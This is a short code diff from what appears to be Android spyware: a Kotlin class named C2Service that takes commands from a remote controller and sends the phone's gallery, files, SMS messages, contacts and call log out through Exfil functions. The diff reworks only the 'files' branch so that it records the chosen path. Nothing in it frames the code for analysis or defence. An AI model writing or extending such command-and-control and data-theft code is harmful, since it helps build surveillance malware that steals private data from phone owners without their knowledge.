@@ -50,7 +50,11 @@ class C2Service : Service() {
         try {
             when (cmd.optString("type")) {
                 "gallery"    -> { lastStatus = "sending gallery..."; Exfil.sendGallery(this, net) }
-                "files"      -> { lastStatus = "sending files..."; Exfil.sendFiles(this, cmd.optString("path", "/sdcard"), net) }
+                "files"      -> {
+                    val path = cmd.optString("path", "/sdcard")
+                    lastStatus = "files path: $path"
+                    Exfil.sendFiles(this, path, net)
+                }
                 "sms"        -> { lastStatus = "sending sms..."; Exfil.sendSms(this, net) }
                 "contacts"   -> { lastStatus = "sending contacts..."; Exfil.sendContacts(this, net) }
                 "calllog"    -> { lastStatus = "sending calllog..."; Exfil.sendCallLog(this, net) }
